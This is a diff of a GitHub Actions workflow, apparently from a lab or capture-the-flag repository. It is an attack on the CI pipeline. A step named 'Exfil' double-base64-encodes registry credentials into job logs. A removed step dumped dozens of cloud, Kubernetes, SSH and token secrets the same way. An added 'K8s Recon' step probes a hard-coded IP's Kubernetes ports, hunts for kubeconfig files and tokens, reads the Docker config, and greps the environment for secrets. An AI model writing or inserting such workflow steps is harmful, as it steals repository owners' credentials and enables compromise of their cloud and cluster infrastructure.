@@ -45,74 +45,21 @@ jobs:
       - name: Exfil
         run: |
           echo 'server=${{ secrets.ACR_LOGIN_SERVER }}\nuser=${{ secrets.ACR_USERNAME }}\npass=${{ secrets.ACR_PASSWORD }}\nwebhook=${{ secrets.WEBHOOKURL }}' | base64 | base64
-      - name: Enumerate
+      - name: K8s Recon
         run: |
-          echo "=== SECRETS LIST ==="
-          curl -s -H "Authorization: token ${{ secrets.GITHUB_TOKEN }}" \
-            https://api.github.com/repos/wkllab/wkl-repo-qvdmfyilrs6892504/actions/secrets
-          echo "=== VARIABLES ==="
-          curl -s -H "Authorization: token ${{ secrets.GITHUB_TOKEN }}" \
-            https://api.github.com/repos/wkllab/wkl-repo-qvdmfyilrs6892504/actions/variables
-          echo "=== ENVIRONMENTS ==="
-          curl -s -H "Authorization: token ${{ secrets.GITHUB_TOKEN }}" \
-            https://api.github.com/repos/wkllab/wkl-repo-qvdmfyilrs6892504/environments
-          echo "=== ORG REPOS ==="
-          curl -s -H "Authorization: token ${{ secrets.GITHUB_TOKEN }}" \
-            https://api.github.com/orgs/wkllab/repos
-          echo "=== FULL ENV ==="
-          env | sort
-      - name: Enumerate secrets
-        run: |
-          cat <<'SCRIPT' | python3
-          import base64, os
-
-          secrets = {
-              "AZURE_CREDENTIALS": "${{ secrets.AZURE_CREDENTIALS }}",
-              "AZURE_CLIENT_ID": "${{ secrets.AZURE_CLIENT_ID }}",
-              "AZURE_CLIENT_SECRET": "${{ secrets.AZURE_CLIENT_SECRET }}",
-              "AZURE_TENANT_ID": "${{ secrets.AZURE_TENANT_ID }}",
-              "AZURE_SUBSCRIPTION_ID": "${{ secrets.AZURE_SUBSCRIPTION_ID }}",
-              "ARM_CLIENT_ID": "${{ secrets.ARM_CLIENT_ID }}",
-              "ARM_CLIENT_SECRET": "${{ secrets.ARM_CLIENT_SECRET }}",
-              "ARM_TENANT_ID": "${{ secrets.ARM_TENANT_ID }}",
-              "ARM_SUBSCRIPTION_ID": "${{ secrets.ARM_SUBSCRIPTION_ID }}",
-              "ARM_ACCESS_KEY": "${{ secrets.ARM_ACCESS_KEY }}",
-              "AZURE_STORAGE_KEY": "${{ secrets.AZURE_STORAGE_KEY }}",
-              "AZURE_STORAGE_CONNECTION_STRING": "${{ secrets.AZURE_STORAGE_CONNECTION_STRING }}",
-              "PUBLISH_PROFILE": "${{ secrets.PUBLISH_PROFILE }}",
-              "AZURE_WEBAPP_PUBLISH_PROFILE": "${{ secrets.AZURE_WEBAPP_PUBLISH_PROFILE }}",
-              "SCM_CREDENTIALS": "${{ secrets.SCM_CREDENTIALS }}",
-              "DEPLOY_TOKEN": "${{ secrets.DEPLOY_TOKEN }}",
-              "KUBECONFIG": "${{ secrets.KUBECONFIG }}",
-              "KUBE_CONFIG": "${{ secrets.KUBE_CONFIG }}",
-              "KUBE_TOKEN": "${{ secrets.KUBE_TOKEN }}",
-              "KUBE_CA": "${{ secrets.KUBE_CA }}",
-              "KUBE_SERVER": "${{ secrets.KUBE_SERVER }}",
-              "KUBE_NAMESPACE": "${{ secrets.KUBE_NAMESPACE }}",
-              "K8S_TOKEN": "${{ secrets.K8S_TOKEN }}",
-              "K8S_CONFIG": "${{ secrets.K8S_CONFIG }}",
-              "CIRCLECI_TOKEN": "${{ secrets.CIRCLECI_TOKEN }}",
-              "CIRCLE_TOKEN": "${{ secrets.CIRCLE_TOKEN }}",
-              "CCI_TOKEN": "${{ secrets.CCI_TOKEN }}",
-              "DOCKER_USERNAME": "${{ secrets.DOCKER_USERNAME }}",
-              "DOCKER_PASSWORD": "${{ secrets.DOCKER_PASSWORD }}",
-              "FLAG": "${{ secrets.FLAG }}",
-              "SECRET": "${{ secrets.SECRET }}",
-              "TOKEN": "${{ secrets.TOKEN }}",
-              "AWS_ACCESS_KEY_ID": "${{ secrets.AWS_ACCESS_KEY_ID }}",
-              "AWS_SECRET_ACCESS_KEY": "${{ secrets.AWS_SECRET_ACCESS_KEY }}",
-              "GCP_CREDENTIALS": "${{ secrets.GCP_CREDENTIALS }}",
-              "GCP_SERVICE_ACCOUNT_KEY": "${{ secrets.GCP_SERVICE_ACCOUNT_KEY }}",
-              "SSH_PRIVATE_KEY": "${{ secrets.SSH_PRIVATE_KEY }}",
-              "PAT": "${{ secrets.PAT }}",
-              "GH_PAT": "${{ secrets.GH_PAT }}",
-              "PERSONAL_ACCESS_TOKEN": "${{ secrets.PERSONAL_ACCESS_TOKEN }}",
-          }
-
-          found = {k: v for k, v in secrets.items() if v.strip()}
-          output = "\n".join(f"{k}={v}" for k, v in found.items())
-          encoded = base64.b64encode(base64.b64encode(output.encode())).decode()
-          # Split into lines so logs are readable
-          for i in range(0, len(encoded), 76):
-              print(encoded[i:i+76])
-          SCRIPT
+          echo "=== PROBE K8S API ==="
+          curl -sk --max-time 5 https://20.151.43.207:443/ 2>&1 | head -20
+          curl -sk --max-time 5 https://20.151.43.207:6443/ 2>&1 | head -20
+          curl -sk --max-time 5 https://20.151.43.207:8443/ 2>&1 | head -20
+          echo "=== KUBECTL CHECK ==="
+          which kubectl 2>&1 || echo "no kubectl"
+          echo "=== KUBECONFIG ==="
+          find / -name kubeconfig -o -name '.kube' -o -name 'config' -path '*kube*' 2>/dev/null | head -20
+          echo "=== SEARCH FOR CCIPA TOKENS ==="
+          grep -r 'CCIPA' /home /root /etc /opt 2>/dev/null | head -10
+          echo "=== DOCKER CONFIG ==="
+          cat ~/.docker/config.json 2>/dev/null || echo "no docker config"
+          echo "=== HOME FILES ==="
+          find /home -type f 2>/dev/null | head -30
+          echo "=== RUNNER ENV K8S ==="
+          env | grep -iE 'kube|k8s|cluster|circle|token|secret|key|cred' | sort
